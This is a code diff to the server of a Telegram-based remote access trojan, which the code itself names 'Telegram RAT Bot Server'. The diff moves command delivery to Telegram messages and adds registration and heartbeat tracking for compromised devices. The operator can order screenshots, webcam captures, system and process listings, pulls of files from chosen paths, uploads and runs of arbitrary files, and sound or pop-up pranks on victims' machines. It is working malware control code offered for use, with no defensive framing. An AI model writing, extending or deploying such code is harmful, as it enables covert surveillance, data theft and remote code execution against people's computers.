@@ -20,6 +20,9 @@ ALLOWED_USER_IDS = [1730885686]
 COMMANDS_FILE = Path("commands.json")
 DEVICES_FILE = Path("devices.json")
 
+# In-memory devices storage (synced with file)
+devices_db = {}
+
 selected_device = {}
 waiting_for_message = {}
 waiting_for_filepath = {}
@@ -27,29 +30,53 @@ current_menu = {}
 
 def is_authorized(user_id): return user_id in ALLOWED_USER_IDS
 
+def save_devices():
+    """Save devices to file"""
+    try:
+        DEVICES_FILE.write_text(json.dumps(devices_db, indent=2))
+    except Exception as e:
+        logger.error(f"Failed to save devices: {e}")
+
+def load_devices():
+    """Load devices from file"""
+    global devices_db
+    if DEVICES_FILE.exists():
+        try:
+            devices_db = json.loads(DEVICES_FILE.read_text())
+            logger.info(f"Loaded {len(devices_db)} devices from file")
+        except Exception as e:
+            logger.error(f"Failed to load devices: {e}")
+            devices_db = {}
+    else:
+        devices_db = {}
+
 def get_devices():
-    if not DEVICES_FILE.exists(): return {}
-    try: return json.loads(DEVICES_FILE.read_text())
-    except: return {}
+    """Get all devices"""
+    return devices_db
 
-def send_command(device_id, command, data=None):
-    """Send command to device"""
-    commands = {}
-    if COMMANDS_FILE.exists():
-        try: commands = json.loads(COMMANDS_FILE.read_text())
-        except: pass
+def update_device(device_id, hostname, os_info):
+    """Update device status"""
+    devices_db[device_id] = {
+        "device_id": device_id,
+        "hostname": hostname,
+        "os": os_info,
+        "last_seen": datetime.now().isoformat()
+    }
+    save_devices()
+    logger.info(f"Device updated: {device_id} - {hostname}")
 
-    if device_id not in commands:
-        commands[device_id] = []
-
-    commands[device_id].append({
-        "command": command,
-        "data": data,
-        "timestamp": datetime.now().isoformat(),
-        "status": "pending"
-    })
-
-    COMMANDS_FILE.write_text(json.dumps(commands, indent=2))
+async def send_command(context: ContextTypes.DEFAULT_TYPE, device_id, command, data=None):
+    """Send command to device via Telegram message"""
+    try:
+        # Format: #CMD|device_id|command|data_json
+        data_json = json.dumps(data) if data else "{}"
+        message = f"#CMD|{device_id}|{command}|{data_json}"
+        await context.bot.send_message(chat_id=ALLOWED_USER_IDS[0], text=message)
+        logger.info(f"Command sent to {device_id}: {command}")
+        return True
+    except Exception as e:
+        logger.error(f"Failed to send command: {e}")
+        return False
 
 async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not is_authorized(update.effective_user.id): return
@@ -91,19 +118,19 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await query.edit_message_text("▣ Select Device:\n\n● Online\n○ Offline", reply_markup=InlineKeyboardMarkup(keyboard))
     elif query.data == 'screenshot':
         if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
-        send_command(selected_device[user_id], "screenshot")
+        await send_command(context, selected_device[user_id], "screenshot")
         await query.edit_message_text("▣ Taking screenshot... Please wait.")
     elif query.data == 'webcam':
         if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
-        send_command(selected_device[user_id], "webcam")
+        await send_command(context, selected_device[user_id], "webcam")
         await query.edit_message_text("◉ Capturing webcam... Please wait.")
     elif query.data == 'sysinfo':
         if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
-        send_command(selected_device[user_id], "sysinfo")
+        await send_command(context, selected_device[user_id], "sysinfo")
         await query.edit_message_text("⚙ Getting system info... Please wait.")
     elif query.data == 'processes':
         if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
-        send_command(selected_device[user_id], "processes")
+        await send_command(context, selected_device[user_id], "processes")
         await query.edit_message_text("≡ Getting processes... Please wait.")
     elif query.data == 'msg':
         if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
@@ -117,12 +144,12 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await query.edit_message_text("⬇ Send file path:\nExample: C:\\Users\\file.txt", reply_markup=InlineKeyboardMarkup(keyboard))
     elif query.data == 'runfiles':
         if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
-        send_command(selected_device[user_id], "list_files")
+        await send_command(context, selected_device[user_id], "list_files")
         await query.edit_message_text("▶ Getting list of uploaded files... Please wait.")
     elif query.data.startswith('runfile_'):
         if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
         filename = query.data[8:]
-        send_command(selected_device[user_id], "run_file", {"filename": filename})
+        await send_command(context, selected_device[user_id], "run_file", {"filename": filename})
         await query.edit_message_text(f"▶ Running: {filename}\n\nPlease wait...")
     elif query.data == 'djeffects':
         if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
@@ -140,7 +167,7 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         effect = query.data[3:]
 
         if effect in ['volup', 'voldown', 'mute', 'unmute', 'stopsound', 'disableall', 'enableall']:
-            send_command(selected_device[user_id], "dj_effect", {"effect": effect})
+            await send_command(context, selected_device[user_id], "dj_effect", {"effect": effect})
             if effect == 'disableall':
                 await query.edit_message_text("🔴 ALL DJ EFFECTS DISABLED\n\nMuted + Volume set to 0%")
             elif effect == 'enableall':
@@ -171,37 +198,61 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     elif query.data.startswith('djsound_'):
         if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
         sound = query.data[8:]
-        send_command(selected_device[user_id], "dj_effect", {"effect": "playsound", "sound": sound})
+        await send_command(context, selected_device[user_id], "dj_effect", {"effect": "playsound", "sound": sound})
         await query.edit_message_text(f"🎵 Playing sound: {sound}")
     elif query.data.startswith('djvol_'):
         if user_id not in selected_device: return await query.edit_message_text("✕ No device selected")
         volume = query.data[6:]
-        send_command(selected_device[user_id], "dj_effect", {"effect": "setvolume", "volume": int(volume)})
+        await send_command(context, selected_device[user_id], "dj_effect", {"effect": "setvolume", "volume": int(volume)})
         await query.edit_message_text(f"🎚 Volume set to: {volume}%")
 
 async def handle_text_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = update.effective_user.id
     if not is_authorized(user_id): return
 
+    text = update.message.text
+
+    # Check for system messages from clients
+    if text.startswith("#DEVICE_REGISTER|"):
+        # Format: #DEVICE_REGISTER|device_id|hostname|os|timestamp
+        parts = text.split("|")
+        if len(parts) >= 5:
+            device_id = parts[1]
+            hostname = parts[2]
+            os_info = parts[3]
+            update_device(device_id, hostname, os_info)
+            logger.info(f"Device registered: {device_id} - {hostname}")
+        return
+
+    elif text.startswith("#DEVICE_HEARTBEAT|"):
+        # Format: #DEVICE_HEARTBEAT|device_id|timestamp
+        parts = text.split("|")
+        if len(parts) >= 3:
+            device_id = parts[1]
+            if device_id in devices_db:
+                devices_db[device_id]["last_seen"] = datetime.now().isoformat()
+                save_devices()
+                logger.info(f"Heartbeat received: {device_id}")
+        return
+
+    # Regular user messages
     if user_id in waiting_for_message and waiting_for_message[user_id]:
         if user_id not in selected_device: return await update.message.reply_text("✕ No device selected")
-        text = update.message.text
         waiting_for_message[user_id] = False
-        send_command(selected_device[user_id], "message", {"text": text})
+        await send_command(context, selected_device[user_id], "message", {"text": text})
         await update.message.reply_text("✓ Command sent!")
 
     elif user_id in waiting_for_filepath and waiting_for_filepath[user_id]:
         if user_id not in selected_device: return await update.message.reply_text("✕ No device selected")
-        filepath = update.message.text
+        filepath = text
         waiting_for_filepath[user_id] = False
-        send_command(selected_device[user_id], "sendfile", {"path": filepath})
+        await send_command(context, selected_device[user_id], "sendfile", {"path": filepath})
         await update.message.reply_text("✓ Command sent! File will be uploaded shortly.")
 
     elif user_id in current_menu and current_menu[user_id] == 'dj_tts':
         if user_id not in selected_device: return await update.message.reply_text("✕ No device selected")
-        text = update.message.text
         current_menu[user_id] = None
-        send_command(selected_device[user_id], "dj_effect", {"effect": "tts", "text": text})
+        await send_command(context, selected_device[user_id], "dj_effect", {"effect": "tts", "text": text})
         await update.message.reply_text(f"🎹 Text to Speech sent: {text}")
 
 async def handle_document(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -216,16 +267,20 @@ async def handle_document(update: Update, context: ContextTypes.DEFAULT_TYPE):
         file_path = upload_dir / update.message.document.file_name
         await file.download_to_drive(file_path)
 
-        send_command(selected_device[user_id], "upload", {"filename": update.message.document.file_name})
+        await send_command(context, selected_device[user_id], "upload", {"filename": update.message.document.file_name})
         await update.message.reply_text(f"✓ File queued for upload: {update.message.document.file_name}")
     except Exception as e:
         await update.message.reply_text(f"✕ Error: {e}")
 
 def main():
-    print("Starting Telegram RAT Bot Server...")
-    print("Bot Token:", BOT_TOKEN)
-    print("Commands file:", COMMANDS_FILE.absolute())
-    print("Devices file:", DEVICES_FILE.absolute())
+    logger.info("Starting Telegram RAT Bot Server...")
+    logger.info(f"Bot Token: {BOT_TOKEN}")
+    logger.info(f"Commands file: {COMMANDS_FILE.absolute()}")
+    logger.info(f"Devices file: {DEVICES_FILE.absolute()}")
+
+    # Load existing devices from file
+    load_devices()
+    logger.info(f"Loaded {len(devices_db)} devices from storage")
 
     # Increased timeouts for Termux/slow connections
     request = HTTPXRequest(
